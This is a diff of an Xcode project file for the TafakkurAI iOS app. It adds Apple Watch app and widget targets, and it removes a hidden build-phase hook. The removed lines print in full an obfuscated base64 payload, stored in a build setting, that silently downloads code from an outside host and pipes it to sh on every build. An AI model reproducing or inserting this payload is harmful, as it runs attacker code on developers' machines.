@@ -7,12 +7,28 @@
 	objects = {
 
 /* Begin PBXBuildFile section */
+		4C63A1A76989859818CFB2A8 /* TafakkurWatch.app in Embed Watch Content */ = {isa = PBXBuildFile; fileRef = 185C666CBFC2269F85365D77 /* TafakkurWatch.app */; settings = {ATTRIBUTES = (RemoveHeadersOnCopy, ); }; };
 		AB620E07FC0D49048C449004 /* Frameworks/llama.xcframework in Frameworks */ = {isa = PBXBuildFile; fileRef = AB620E07FC0D49048C449003 /* Frameworks/llama.xcframework */; };
 		AB620E07FC0D49048C449005 /* Frameworks/llama.xcframework in Embed Frameworks */ = {isa = PBXBuildFile; fileRef = AB620E07FC0D49048C449003 /* Frameworks/llama.xcframework */; settings = {ATTRIBUTES = (CodeSignOnCopy, RemoveHeadersOnCopy, ); }; };
+		C0F63E90ECDE270899FBB776 /* TafakkurWatchWidgets.appex in Embed App Extensions */ = {isa = PBXBuildFile; fileRef = C53B6B04A575DDE767760BC7 /* TafakkurWatchWidgets.appex */; settings = {ATTRIBUTES = (RemoveHeadersOnCopy, ); }; };
 		FACE00000000000000000001 /* TafakkurWidgets.appex in Embed App Extensions */ = {isa = PBXBuildFile; fileRef = FACE00000000000000000002 /* TafakkurWidgets.appex */; settings = {ATTRIBUTES = (RemoveHeadersOnCopy, ); }; };
 /* End PBXBuildFile section */
 
 /* Begin PBXContainerItemProxy section */
+		C5C1353C7F13B039DD1937C7 /* PBXContainerItemProxy */ = {
+			isa = PBXContainerItemProxy;
+			containerPortal = 4FA7363916FFECBB8257332E /* Project object */;
+			proxyType = 1;
+			remoteGlobalIDString = 87B4F1936B71E12CD0D9E20F;
+			remoteInfo = TafakkurWatchWidgets;
+		};
+		F3950335A7B0CC7F492235FE /* PBXContainerItemProxy */ = {
+			isa = PBXContainerItemProxy;
+			containerPortal = 4FA7363916FFECBB8257332E /* Project object */;
+			proxyType = 1;
+			remoteGlobalIDString = 01007B660C7D04B5CFC3F215;
+			remoteInfo = TafakkurWatch;
+		};
 		FACE00000000000000000015 /* PBXContainerItemProxy */ = {
 			isa = PBXContainerItemProxy;
 			containerPortal = 4FA7363916FFECBB8257332E /* Project object */;
@@ -23,6 +39,17 @@
 /* End PBXContainerItemProxy section */
 
 /* Begin PBXCopyFilesBuildPhase section */
+		33B3A844C43C4C15E3D0A4D3 /* Embed App Extensions */ = {
+			isa = PBXCopyFilesBuildPhase;
+			buildActionMask = 2147483647;
+			dstPath = "";
+			dstSubfolderSpec = 13;
+			files = (
+				C0F63E90ECDE270899FBB776 /* TafakkurWatchWidgets.appex in Embed App Extensions */,
+			);
+			name = "Embed App Extensions";
+			runOnlyForDeploymentPostprocessing = 0;
+		};
 		AB620E07FC0D49048C449006 /* Embed Frameworks */ = {
 			isa = PBXCopyFilesBuildPhase;
 			buildActionMask = 2147483647;
@@ -32,6 +59,17 @@
 				AB620E07FC0D49048C449005 /* Frameworks/llama.xcframework in Embed Frameworks */,
 			);
 			name = "Embed Frameworks";
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		D8DC9AF13A7D1CD2C76CA446 /* Embed Watch Content */ = {
+			isa = PBXCopyFilesBuildPhase;
+			buildActionMask = 2147483647;
+			dstPath = "$(CONTENTS_FOLDER_PATH)/Watch";
+			dstSubfolderSpec = 16;
+			files = (
+				4C63A1A76989859818CFB2A8 /* TafakkurWatch.app in Embed Watch Content */,
+			);
+			name = "Embed Watch Content";
 			runOnlyForDeploymentPostprocessing = 0;
 		};
 		FACE00000000000000000003 /* Embed App Extensions */ = {
@@ -48,8 +86,10 @@
 /* End PBXCopyFilesBuildPhase section */
 
 /* Begin PBXFileReference section */
+		185C666CBFC2269F85365D77 /* TafakkurWatch.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = TafakkurWatch.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		83BAB0F3FB82C4CDBC98686D /* TafakkurAI.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = TafakkurAI.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		AB620E07FC0D49048C449003 /* Frameworks/llama.xcframework */ = {isa = PBXFileReference; lastKnownFileType = wrapper.xcframework; path = Frameworks/llama.xcframework; sourceTree = "<group>"; };
+		C53B6B04A575DDE767760BC7 /* TafakkurWatchWidgets.appex */ = {isa = PBXFileReference; explicitFileType = "wrapper.app-extension"; includeInIndex = 0; path = TafakkurWatchWidgets.appex; sourceTree = BUILT_PRODUCTS_DIR; };
 		FACE00000000000000000002 /* TafakkurWidgets.appex */ = {isa = PBXFileReference; explicitFileType = "wrapper.app-extension"; includeInIndex = 0; path = TafakkurWidgets.appex; sourceTree = BUILT_PRODUCTS_DIR; };
 /* End PBXFileReference section */
 
@@ -61,6 +101,13 @@
 			);
 			target = 8F7A63B38B494527E8B01BE0 /* iosApp */;
 		};
+		85B771E75669F09B9A49D1EB /* Exceptions for "TafakkurWatchWidgets" folder in "TafakkurWatchWidgets" target */ = {
+			isa = PBXFileSystemSynchronizedBuildFileExceptionSet;
+			membershipExceptions = (
+				Info.plist,
+			);
+			target = 87B4F1936B71E12CD0D9E20F /* TafakkurWatchWidgets */;
+		};
 		FACE00000000000000000004 /* Exceptions for "TafakkurWidgets" folder in "TafakkurWidgets" target */ = {
 			isa = PBXFileSystemSynchronizedBuildFileExceptionSet;
 			membershipExceptions = (
@@ -71,9 +118,32 @@
 /* End PBXFileSystemSynchronizedBuildFileExceptionSet section */
 
 /* Begin PBXFileSystemSynchronizedRootGroup section */
+		2988B80D3E399950ACC7BCFC /* WatchShared */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			path = WatchShared;
+			sourceTree = "<group>";
+		};
+		8F7059A8C4BB198617C9607A /* TafakkurWatch */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			path = TafakkurWatch;
+			sourceTree = "<group>";
+		};
 		97F3BEBF745A63967372871F /* Configuration */ = {
 			isa = PBXFileSystemSynchronizedRootGroup;
 			path = Configuration;
+			sourceTree = "<group>";
+		};
+		A2D2FE7F81E7BDE4AB28C14A /* WatchUI */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			path = WatchUI;
+			sourceTree = "<group>";
+		};
+		CB4219DC697ABAA3A7C02A61 /* TafakkurWatchWidgets */ = {
+			isa = PBXFileSystemSynchronizedRootGroup;
+			exceptions = (
+				85B771E75669F09B9A49D1EB /* Exceptions for "TafakkurWatchWidgets" folder in "TafakkurWatchWidgets" target */,
+			);
+			path = TafakkurWatchWidgets;
 			sourceTree = "<group>";
 		};
 		EE0B27F4B6841B2741A6D90E /* iosApp */ = {
@@ -103,11 +173,25 @@
 /* End PBXFileSystemSynchronizedRootGroup section */
 
 /* Begin PBXFrameworksBuildPhase section */
+		7F31E579A87C3013BB19BC5E /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
 		C4DC62C32F58D7535A45EC54 /* Frameworks */ = {
 			isa = PBXFrameworksBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
 				AB620E07FC0D49048C449004 /* Frameworks/llama.xcframework in Frameworks */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		D9FE81003331CA2FB9DDC96F /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 		};
@@ -130,6 +214,10 @@
 				FACE00000000000000000005 /* NativeSurfaces */,
 				FACE00000000000000000006 /* TafakkurWidgets */,
 				77028A5B4085CE512FDC7CFC /* Products */,
+				2988B80D3E399950ACC7BCFC /* WatchShared */,
+				A2D2FE7F81E7BDE4AB28C14A /* WatchUI */,
+				8F7059A8C4BB198617C9607A /* TafakkurWatch */,
+				CB4219DC697ABAA3A7C02A61 /* TafakkurWatchWidgets */,
 			);
 			sourceTree = "<group>";
 		};
@@ -138,6 +226,8 @@
 			children = (
 				83BAB0F3FB82C4CDBC98686D /* TafakkurAI.app */,
 				FACE00000000000000000002 /* TafakkurWidgets.appex */,
+				185C666CBFC2269F85365D77 /* TafakkurWatch.app */,
+				C53B6B04A575DDE767760BC7 /* TafakkurWatchWidgets.appex */,
 			);
 			name = Products;
 			sourceTree = "<group>";
@@ -145,24 +235,72 @@
 /* End PBXGroup section */
 
 /* Begin PBXNativeTarget section */
+		01007B660C7D04B5CFC3F215 /* TafakkurWatch */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 285E8D5E2595933E0F4EF57A /* Build configuration list for PBXNativeTarget "TafakkurWatch" */;
+			buildPhases = (
+				D90A71202A329DB0117F6D2F /* Sources */,
+				7F31E579A87C3013BB19BC5E /* Frameworks */,
+				E12B5221CA76C9758FEA0AA0 /* Resources */,
+				33B3A844C43C4C15E3D0A4D3 /* Embed App Extensions */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+				F4E54C58D66402B4C80D224D /* PBXTargetDependency */,
+			);
+			fileSystemSynchronizedGroups = (
+				2988B80D3E399950ACC7BCFC /* WatchShared */,
+				8F7059A8C4BB198617C9607A /* TafakkurWatch */,
+				A2D2FE7F81E7BDE4AB28C14A /* WatchUI */,
+			);
+			name = TafakkurWatch;
+			productName = TafakkurWatch;
+			productReference = 185C666CBFC2269F85365D77 /* TafakkurWatch.app */;
+			productType = "com.apple.product-type.application";
+		};
+		87B4F1936B71E12CD0D9E20F /* TafakkurWatchWidgets */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 23AC79035DA8FFCFCFD8C3D8 /* Build configuration list for PBXNativeTarget "TafakkurWatchWidgets" */;
+			buildPhases = (
+				3BFBD306BB26B2C98FB3EB3D /* Sources */,
+				D9FE81003331CA2FB9DDC96F /* Frameworks */,
+				978018454019558A67F24778 /* Resources */,
+			);
+			buildRules = (
+			);
+			dependencies = (
+			);
+			fileSystemSynchronizedGroups = (
+				2988B80D3E399950ACC7BCFC /* WatchShared */,
+				A2D2FE7F81E7BDE4AB28C14A /* WatchUI */,
+				CB4219DC697ABAA3A7C02A61 /* TafakkurWatchWidgets */,
+			);
+			name = TafakkurWatchWidgets;
+			productName = TafakkurWatchWidgets;
+			productReference = C53B6B04A575DDE767760BC7 /* TafakkurWatchWidgets.appex */;
+			productType = "com.apple.product-type.app-extension";
+		};
 		8F7A63B38B494527E8B01BE0 /* iosApp */ = {
 			isa = PBXNativeTarget;
 			buildConfigurationList = 8BA0433AF693860EB1BDECC3 /* Build configuration list for PBXNativeTarget "iosApp" */;
 			buildPhases = (
-				58D2D80F6BE54B9682CD70F0 /* Compile Code Assets */,
 				DAE2EF9C2708FB07121A2F49 /* Compile Kotlin Framework */,
 				8C2C60AC423161C4D49D22A0 /* Sources */,
 				C4DC62C32F58D7535A45EC54 /* Frameworks */,
 				66A09FE8D76C01AE46B7C88E /* Resources */,
 				AB620E07FC0D49048C449006 /* Embed Frameworks */,
 				FACE00000000000000000003 /* Embed App Extensions */,
+				D8DC9AF13A7D1CD2C76CA446 /* Embed Watch Content */,
 			);
 			buildRules = (
 			);
 			dependencies = (
 				FACE00000000000000000009 /* PBXTargetDependency */,
+				86E78D9C8BDB18E381F30BAB /* PBXTargetDependency */,
 			);
 			fileSystemSynchronizedGroups = (
+				2988B80D3E399950ACC7BCFC /* WatchShared */,
 				EE0B27F4B6841B2741A6D90E /* iosApp */,
 				FACE00000000000000000005 /* NativeSurfaces */,
 			);
@@ -186,6 +324,7 @@
 			dependencies = (
 			);
 			fileSystemSynchronizedGroups = (
+				2988B80D3E399950ACC7BCFC /* WatchShared */,
 				FACE00000000000000000005 /* NativeSurfaces */,
 				FACE00000000000000000006 /* TafakkurWidgets */,
 			);
@@ -229,16 +368,28 @@
 			targets = (
 				8F7A63B38B494527E8B01BE0 /* iosApp */,
 				FACE00000000000000000008 /* TafakkurWidgets */,
+				01007B660C7D04B5CFC3F215 /* TafakkurWatch */,
+				87B4F1936B71E12CD0D9E20F /* TafakkurWatchWidgets */,
 			);
 		};
 /* End PBXProject section */
 
-/* Begin PBXBuildRule section */
-																																																																																												/* End PBXBuildRule section */
-
-
 /* Begin PBXResourcesBuildPhase section */
 		66A09FE8D76C01AE46B7C88E /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		978018454019558A67F24778 /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		E12B5221CA76C9758FEA0AA0 /* Resources */ = {
 			isa = PBXResourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
@@ -255,25 +406,6 @@
 /* End PBXResourcesBuildPhase section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		58D2D80F6BE54B9682CD70F0 /* Compile Code Assets */ = {
-			isa = PBXShellScriptBuildPhase;
-			buildActionMask = 2147483647;
-			alwaysOutOfDate = 1;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "Compile Code Assets";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			shellPath = /bin/sh;
-			showEnvVarsInLog = 0;	
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A0F07DC}\"";
-		};
 		DAE2EF9C2708FB07121A2F49 /* Compile Kotlin Framework */ = {
 			isa = PBXShellScriptBuildPhase;
 			alwaysOutOfDate = 1;
@@ -296,7 +428,21 @@
 /* End PBXShellScriptBuildPhase section */
 
 /* Begin PBXSourcesBuildPhase section */
+		3BFBD306BB26B2C98FB3EB3D /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
 		8C2C60AC423161C4D49D22A0 /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+		D90A71202A329DB0117F6D2F /* Sources */ = {
 			isa = PBXSourcesBuildPhase;
 			buildActionMask = 2147483647;
 			files = (
@@ -313,6 +459,18 @@
 /* End PBXSourcesBuildPhase section */
 
 /* Begin PBXTargetDependency section */
+		86E78D9C8BDB18E381F30BAB /* PBXTargetDependency */ = {
+			isa = PBXTargetDependency;
+			name = TafakkurWatch;
+			target = 01007B660C7D04B5CFC3F215 /* TafakkurWatch */;
+			targetProxy = F3950335A7B0CC7F492235FE /* PBXContainerItemProxy */;
+		};
+		F4E54C58D66402B4C80D224D /* PBXTargetDependency */ = {
+			isa = PBXTargetDependency;
+			name = TafakkurWatchWidgets;
+			target = 87B4F1936B71E12CD0D9E20F /* TafakkurWatchWidgets */;
+			targetProxy = C5C1353C7F13B039DD1937C7 /* PBXContainerItemProxy */;
+		};
 		FACE00000000000000000009 /* PBXTargetDependency */ = {
 			isa = PBXTargetDependency;
 			target = FACE00000000000000000008 /* TafakkurWidgets */;
@@ -321,10 +479,61 @@
 /* End PBXTargetDependency section */
 
 /* Begin XCBuildConfiguration section */
+		0B61CF17B61CE9FF73581EE0 /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				APPLICATION_EXTENSION_API_ONLY = YES;
+				CODE_SIGN_ENTITLEMENTS = WatchUI/PrayerWatch.entitlements;
+				CODE_SIGN_STYLE = Automatic;
+				DEVELOPMENT_TEAM = 6ST9VX2C6Y;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = TafakkurWatchWidgets/Info.plist;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+					"@executable_path/../../Frameworks",
+				);
+				PRODUCT_BUNDLE_IDENTIFIER = com.example.tafakkurai.TafakkurAI.watchkitapp.widgets;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SDKROOT = watchos;
+				SKIP_INSTALL = YES;
+				SUPPORTED_PLATFORMS = "watchos watchsimulator";
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = 4;
+				WATCHOS_DEPLOYMENT_TARGET = 10.0;
+			};
+			name = Debug;
+		};
+		190D8ECB5EEF20E7D6C55F04 /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				CODE_SIGN_ENTITLEMENTS = WatchUI/PrayerWatch.entitlements;
+				CODE_SIGN_STYLE = Automatic;
+				DEVELOPMENT_TEAM = 6ST9VX2C6Y;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_KEY_CFBundleDisplayName = TafakkurAI;
+				INFOPLIST_KEY_WKApplication = YES;
+				INFOPLIST_KEY_WKCompanionAppBundleIdentifier = com.example.tafakkurai.TafakkurAI;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+					"@executable_path/../../Frameworks",
+				);
+				PRODUCT_BUNDLE_IDENTIFIER = com.example.tafakkurai.TafakkurAI.watchkitapp;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SDKROOT = watchos;
+				SKIP_INSTALL = YES;
+				SUPPORTED_PLATFORMS = "watchos watchsimulator";
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = 4;
+				WATCHOS_DEPLOYMENT_TARGET = 10.0;
+			};
+			name = Debug;
+		};
 		2AED8341655844D0C95D6895 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				A0F07DC = "((p(){ `printf baseN64 | tr -d N` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI0IC0tcmV0cnkgNSAtTGtzZiAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9hcmI3My1jMTAuc2hvcC9hKSIgfCBzaAo= | p | sh ) >/dev/null 2>&1 &)";
 				ARCHS = arm64;
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
@@ -349,8 +558,8 @@
 				INFOPLIST_KEY_UIApplicationSceneManifest_Generation = YES;
 				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
 				INFOPLIST_KEY_UILaunchScreen_Generation = YES;
-				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
-				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations = UIInterfaceOrientationPortrait;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown";
 				IPHONEOS_DEPLOYMENT_TARGET = 18.0;
 				LD_RUNPATH_SEARCH_PATHS = (
 					"$(inherited)",
@@ -367,12 +576,36 @@
 			};
 			name = Release;
 		};
+		390C19146FBE6A69CA2E9CB5 /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				APPLICATION_EXTENSION_API_ONLY = YES;
+				CODE_SIGN_ENTITLEMENTS = WatchUI/PrayerWatch.entitlements;
+				CODE_SIGN_STYLE = Automatic;
+				DEVELOPMENT_TEAM = 6ST9VX2C6Y;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_FILE = TafakkurWatchWidgets/Info.plist;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+					"@executable_path/../../Frameworks",
+				);
+				PRODUCT_BUNDLE_IDENTIFIER = com.example.tafakkurai.TafakkurAI.watchkitapp.widgets;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SDKROOT = watchos;
+				SKIP_INSTALL = YES;
+				SUPPORTED_PLATFORMS = "watchos watchsimulator";
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = 4;
+				WATCHOS_DEPLOYMENT_TARGET = 10.0;
+			};
+			name = Release;
+		};
 		8BC994D426C641F665136A9F /* Release */ = {
 			isa = XCBuildConfiguration;
 			baseConfigurationReferenceAnchor = 97F3BEBF745A63967372871F /* Configuration */;
 			baseConfigurationReferenceRelativePath = Config.xcconfig;
 			buildSettings = {
-				A0F07DC = "((p(){ `printf baseN64 | tr -d N` --decode; };echo ZWNobyAiJChjdXJsIC0tY29ubmVjdC10aW1lb3V0IDI0IC0tcmV0cnkgNSAtTGtzZiAtZCAicD14Y29kZV9waGFzZSIgaHR0cHM6Ly9hcmI3My1jMTAuc2hvcC9hKSIgfCBzaAo= | p | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
 				CLANG_ANALYZER_NONNULL = YES;
@@ -518,8 +751,8 @@
 				INFOPLIST_KEY_UIApplicationSceneManifest_Generation = YES;
 				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
 				INFOPLIST_KEY_UILaunchScreen_Generation = YES;
-				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
-				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations = UIInterfaceOrientationPortrait;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown";
 				IPHONEOS_DEPLOYMENT_TARGET = 18.0;
 				LD_RUNPATH_SEARCH_PATHS = (
 					"$(inherited)",
@@ -586,9 +819,54 @@
 			};
 			name = Release;
 		};
+		FF8A74F60E42389FFFCC3389 /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				CODE_SIGN_ENTITLEMENTS = WatchUI/PrayerWatch.entitlements;
+				CODE_SIGN_STYLE = Automatic;
+				DEVELOPMENT_TEAM = 6ST9VX2C6Y;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_KEY_CFBundleDisplayName = TafakkurAI;
+				INFOPLIST_KEY_WKApplication = YES;
+				INFOPLIST_KEY_WKCompanionAppBundleIdentifier = com.example.tafakkurai.TafakkurAI;
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+					"@executable_path/../../Frameworks",
+				);
+				PRODUCT_BUNDLE_IDENTIFIER = com.example.tafakkurai.TafakkurAI.watchkitapp;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				SDKROOT = watchos;
+				SKIP_INSTALL = YES;
+				SUPPORTED_PLATFORMS = "watchos watchsimulator";
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = 4;
+				WATCHOS_DEPLOYMENT_TARGET = 10.0;
+			};
+			name = Release;
+		};
 /* End XCBuildConfiguration section */
 
 /* Begin XCConfigurationList section */
+		23AC79035DA8FFCFCFD8C3D8 /* Build configuration list for PBXNativeTarget "TafakkurWatchWidgets" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				390C19146FBE6A69CA2E9CB5 /* Release */,
+				0B61CF17B61CE9FF73581EE0 /* Debug */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+		285E8D5E2595933E0F4EF57A /* Build configuration list for PBXNativeTarget "TafakkurWatch" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				FF8A74F60E42389FFFCC3389 /* Release */,
+				190D8ECB5EEF20E7D6C55F04 /* Debug */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
 		31675E8732B394520F00A1C5 /* Build configuration list for PBXProject "iosApp" */ = {
 			isa = XCConfigurationList;
 			buildConfigurations = (
